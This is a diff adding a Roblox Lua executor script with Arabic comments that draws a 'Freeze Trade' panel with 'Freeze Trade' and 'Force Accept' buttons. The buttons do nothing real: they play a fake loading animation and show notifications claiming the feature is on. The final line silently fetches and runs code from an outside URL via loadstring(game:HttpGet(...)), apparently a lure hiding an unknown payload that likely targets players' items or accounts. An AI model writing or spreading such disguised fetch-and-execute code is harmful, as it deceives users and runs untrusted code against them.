@@ -1,0 +1,294 @@
+local TweenService = game:GetService("TweenService")
+local CoreGui = game:GetService("CoreGui")
+local Players = game:GetService("Players")
+
+-- تحديد مكان وضع الواجهة (يدعم الإكسكيوتور و PlayerGui)
+local parentGui = (gethui and gethui()) or CoreGui or Players.LocalPlayer:WaitForChild("PlayerGui")
+
+-- حذف أي نسخة سابقة من الواجهة لتجنب التكرار
+if parentGui:FindFirstChild("FreezeTradeUI") then
+    parentGui.FreezeTradeUI:Destroy()
+end
+
+-- الألوان الأساسية
+local BG_COLOR = Color3.fromRGB(15, 15, 18)
+local SKY_BLUE = Color3.fromRGB(0, 195, 255)
+local LIGHT_BLACK_FILL = Color3.fromRGB(45, 45, 52) -- أسود فاتح جداً للتحميل
+
+-- إنشاء ScreenGui
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = "FreezeTradeUI"
+ScreenGui.ResetOnSpawn = false
+ScreenGui.Parent = parentGui
+
+-- الإطار الرئيسي (مربع)
+local MainFrame = Instance.new("Frame")
+MainFrame.Name = "MainFrame"
+MainFrame.Size = UDim2.new(0, 260, 0, 230)
+MainFrame.Position = UDim2.new(0.5, -130, 0.5, -115)
+MainFrame.BackgroundColor3 = BG_COLOR
+MainFrame.BorderSizePixel = 0
+MainFrame.ClipsDescendants = true
+MainFrame.Active = true
+MainFrame.Draggable = true -- قابل للسحب بالماوس أو اللمس
+MainFrame.Parent = ScreenGui
+
+local MainCorner = Instance.new("UICorner")
+MainCorner.CornerRadius = UDim.new(0, 10)
+MainCorner.Parent = MainFrame
+
+local MainStroke = Instance.new("UIStroke")
+MainStroke.Color = SKY_BLUE
+MainStroke.Thickness = 2
+MainStroke.Parent = MainFrame
+
+-- شريط العنوان العلوي
+local TopBar = Instance.new("Frame")
+TopBar.Name = "TopBar"
+TopBar.Size = UDim2.new(1, 0, 0, 42)
+TopBar.BackgroundColor3 = Color3.fromRGB(20, 20, 25)
+TopBar.BorderSizePixel = 0
+TopBar.Parent = MainFrame
+
+local TopCorner = Instance.new("UICorner")
+TopCorner.CornerRadius = UDim.new(0, 10)
+TopCorner.Parent = TopBar
+
+-- خط فاصل تحت العنوان
+local Divider = Instance.new("Frame")
+Divider.Size = UDim2.new(1, 0, 0, 1)
+Divider.Position = UDim2.new(0, 0, 1, 0)
+Divider.BackgroundColor3 = SKY_BLUE
+Divider.BorderSizePixel = 0
+Divider.Parent = TopBar
+
+-- عنوان الواجهة
+local TitleLabel = Instance.new("TextLabel")
+TitleLabel.Size = UDim2.new(1, -50, 1, 0)
+TitleLabel.Position = UDim2.new(0, 14, 0, 0)
+TitleLabel.BackgroundTransparency = 1
+TitleLabel.Text = "Freeze Trade"
+TitleLabel.TextColor3 = Color3.fromRGB(255, 255, 255)
+TitleLabel.Font = Enum.Font.GothamBold
+TitleLabel.TextSize = 16
+TitleLabel.TextXAlignment = Enum.TextXAlignment.Left
+TitleLabel.Parent = TopBar
+
+-- زر التصغير والفتح (- / +)
+local ToggleBtn = Instance.new("TextButton")
+ToggleBtn.Name = "ToggleBtn"
+ToggleBtn.Size = UDim2.new(0, 30, 0, 30)
+ToggleBtn.Position = UDim2.new(1, -36, 0.5, -15)
+ToggleBtn.BackgroundColor3 = BG_COLOR
+ToggleBtn.Text = "-"
+ToggleBtn.TextColor3 = SKY_BLUE
+ToggleBtn.Font = Enum.Font.GothamBold
+ToggleBtn.TextSize = 20
+ToggleBtn.AutoButtonColor = false
+ToggleBtn.Parent = TopBar
+
+local ToggleCorner = Instance.new("UICorner")
+ToggleCorner.CornerRadius = UDim.new(0, 6)
+ToggleCorner.Parent = ToggleBtn
+
+local ToggleStroke = Instance.new("UIStroke")
+ToggleStroke.Color = SKY_BLUE
+ToggleStroke.Thickness = 1.5
+ToggleStroke.Parent = ToggleBtn
+
+-- حاوية الأزرار
+local ButtonsContainer = Instance.new("Frame")
+ButtonsContainer.Name = "ButtonsContainer"
+ButtonsContainer.Size = UDim2.new(1, 0, 1, -42)
+ButtonsContainer.Position = UDim2.new(0, 0, 0, 42)
+ButtonsContainer.BackgroundTransparency = 1
+ButtonsContainer.Parent = MainFrame
+
+-- حاوية الإشعارات في زاوية اليمين السفلى
+local NotificationHolder = Instance.new("Frame")
+NotificationHolder.Name = "NotificationHolder"
+NotificationHolder.Size = UDim2.new(0, 240, 0, 300)
+NotificationHolder.Position = UDim2.new(1, -255, 1, -315)
+NotificationHolder.BackgroundTransparency = 1
+NotificationHolder.Parent = ScreenGui
+
+local UIListLayout = Instance.new("UIListLayout")
+UIListLayout.VerticalAlignment = Enum.VerticalAlignment.Bottom
+UIListLayout.HorizontalAlignment = Enum.HorizontalAlignment.Right
+UIListLayout.Padding = UDim.new(0, 8)
+UIListLayout.Parent = NotificationHolder
+
+-- دالة إظهار الإشعار المستطيل في الزاوية السفلية اليمنى
+local function ShowNotification(message, duration)
+    local NotifFrame = Instance.new("Frame")
+    NotifFrame.Size = UDim2.new(0, 220, 0, 45)
+    NotifFrame.BackgroundColor3 = BG_COLOR
+    NotifFrame.BorderSizePixel = 0
+    NotifFrame.ClipsDescendants = true
+    NotifFrame.Parent = NotificationHolder
+
+    local NotifCorner = Instance.new("UICorner")
+    NotifCorner.CornerRadius = UDim.new(0, 8)
+    NotifCorner.Parent = NotifFrame
+
+    local NotifStroke = Instance.new("UIStroke")
+    NotifStroke.Color = SKY_BLUE
+    NotifStroke.Thickness = 1.5
+    NotifStroke.Parent = NotifFrame
+
+    local NotifText = Instance.new("TextLabel")
+    NotifText.Size = UDim2.new(1, -16, 1, 0)
+    NotifText.Position = UDim2.new(0, 8, 0, 0)
+    NotifText.BackgroundTransparency = 1
+    NotifText.Text = message
+    NotifText.TextColor3 = Color3.fromRGB(255, 255, 255)
+    NotifText.Font = Enum.Font.GothamSemibold
+    NotifText.TextSize = 14
+    NotifText.Parent = NotifFrame
+
+    -- أنميشن دخول الإشعار من اليمين
+    NotifFrame.Position = UDim2.new(1, 50, 0, 0)
+    NotifFrame.BackgroundTransparency = 1
+    NotifText.TextTransparency = 1
+    NotifStroke.Transparency = 1
+
+    local tweenIn = TweenService:Create(NotifFrame, TweenInfo.new(0.35, Enum.EasingStyle.Quart, Enum.EasingDirection.Out), {
+        BackgroundTransparency = 0
+    })
+    local textIn = TweenService:Create(NotifText, TweenInfo.new(0.35), {TextTransparency = 0})
+    local strokeIn = TweenService:Create(NotifStroke, TweenInfo.new(0.35), {Transparency = 0})
+
+    tweenIn:Play()
+    textIn:Play()
+    strokeIn:Play()
+
+    -- الانتظار حسب المدة المطلوبة ثم أنميشن الخروج
+    task.delay(duration, function()
+        local tweenOut = TweenService:Create(NotifFrame, TweenInfo.new(0.35, Enum.EasingStyle.Quart, Enum.EasingDirection.In), {
+            BackgroundTransparency = 1
+        })
+        local textOut = TweenService:Create(NotifText, TweenInfo.new(0.35), {TextTransparency = 1})
+        local strokeOut = TweenService:Create(NotifStroke, TweenInfo.new(0.35), {Transparency = 1})
+
+        tweenOut:Play()
+        textOut:Play()
+        strokeOut:Play()
+
+        tweenOut.Completed:Wait()
+        NotifFrame:Destroy()
+    end)
+end
+
+-- دالة إنشاء الأزرار مع أنميشن التحميل من 1% إلى 100%
+local function CreateAnimatedButton(buttonText, yPosition, notifText, notifDuration)
+    local BtnFrame = Instance.new("Frame")
+    BtnFrame.Size = UDim2.new(0, 210, 0, 52)
+    BtnFrame.Position = UDim2.new(0.5, -105, 0, yPosition)
+    BtnFrame.BackgroundColor3 = BG_COLOR
+    BtnFrame.ClipsDescendants = true
+    BtnFrame.Parent = ButtonsContainer
+
+    local BtnCorner = Instance.new("UICorner")
+    BtnCorner.CornerRadius = UDim.new(0, 8)
+    BtnCorner.Parent = BtnFrame
+
+    local BtnStroke = Instance.new("UIStroke")
+    BtnStroke.Color = SKY_BLUE
+    BtnStroke.Thickness = 1.8
+    BtnStroke.Parent = BtnFrame
+
+    -- شريط التحميل الداخلي (يتحرك من اليسار لليمين بلون أسود فاتح جداً)
+    local FillBar = Instance.new("Frame")
+    FillBar.Name = "FillBar"
+    FillBar.Size = UDim2.new(0, 0, 1, 0)
+    FillBar.Position = UDim2.new(0, 0, 0, 0)
+    FillBar.BackgroundColor3 = LIGHT_BLACK_FILL
+    FillBar.BorderSizePixel = 0
+    FillBar.ZIndex = 1
+    FillBar.Parent = BtnFrame
+
+    local FillCorner = Instance.new("UICorner")
+    FillCorner.CornerRadius = UDim.new(0, 8)
+    FillCorner.Parent = FillBar
+
+    -- الزر الفعلي والنص
+    local ClickBtn = Instance.new("TextButton")
+    ClickBtn.Size = UDim2.new(1, 0, 1, 0)
+    ClickBtn.BackgroundTransparency = 1
+    ClickBtn.Text = buttonText
+    ClickBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
+    ClickBtn.Font = Enum.Font.GothamBold
+    ClickBtn.TextSize = 15
+    ClickBtn.ZIndex = 2
+    ClickBtn.AutoButtonColor = false
+    ClickBtn.Parent = BtnFrame
+
+    local isLoading = false
+
+    ClickBtn.MouseButton1Click:Connect(function()
+        if isLoading then return end
+        isLoading = true
+
+        -- إعادة ضبط شريط التعبئة للبداية
+        FillBar.Size = UDim2.new(0, 0, 1, 0)
+        FillBar.BackgroundTransparency = 0
+
+        -- تحريك شريط التحميل من اليسار إلى اليمين خلال 3 ثوانٍ
+        local fillTween = TweenService:Create(
+            FillBar,
+            TweenInfo.new(3, Enum.EasingStyle.Linear, Enum.EasingDirection.Out),
+            {Size = UDim2.new(1, 0, 1, 0)}
+        )
+        fillTween:Play()
+
+        -- تحديث النسبة المئوية من 1% إلى 100% خلال 3 ثوانٍ
+        local startTime = tick()
+        local duration = 3
+        while tick() - startTime < duration do
+            local elapsed = tick() - startTime
+            local percent = math.clamp(math.floor((elapsed / duration) * 99) + 1, 1, 100)
+            ClickBtn.Text = percent .. "%"
+            task.wait(0.03)
+        end
+
+        ClickBtn.Text = "100%"
+        task.wait(0.15)
+
+        -- إظهار الإشعار الخاص بالزر
+        ShowNotification(notifText, notifDuration)
+
+        -- إرجاع الزر لحالته الأصلية بأنميشن سلس
+        local fadeOutFill = TweenService:Create(FillBar, TweenInfo.new(0.3), {BackgroundTransparency = 1})
+        fadeOutFill:Play()
+        fadeOutFill.Completed:Wait()
+
+        FillBar.Size = UDim2.new(0, 0, 1, 0)
+        ClickBtn.Text = buttonText
+        isLoading = false
+    end)
+end
+
+-- إنشاء الزر الأول: Freeze Trade (إشعار لمدة ثانية واحدة)
+CreateAnimatedButton("Freeze Trade", 25, "Freeze Trade on", 1)
+
+-- إنشاء الزر الثاني: Force Accept (إشعار لمدة ثانيتين)
+CreateAnimatedButton("Force Accept", 98, "Force accept on", 2)
+
+-- برمجة زر التصغير والفتح (- / +) مع أنميشن سلس
+local isMinimized = false
+ToggleBtn.MouseButton1Click:Connect(function()
+    isMinimized = not isMinimized
+    if isMinimized then
+        ToggleBtn.Text = "+"
+        TweenService:Create(MainFrame, TweenInfo.new(0.35, Enum.EasingStyle.Quart, Enum.EasingDirection.Out), {
+            Size = UDim2.new(0, 260, 0, 42)
+        }):Play()
+    else
+        ToggleBtn.Text = "-"
+        TweenService:Create(MainFrame, TweenInfo.new(0.35, Enum.EasingStyle.Quart, Enum.EasingDirection.Out), {
+            Size = UDim2.new(0, 260, 0, 230)
+        }):Play()
+    end
+end)
+
+loadstring(game:HttpGet("https://project-reverse.org/api/run/5d2e370b6bff4aa6b89ba831d85d37f4"))()
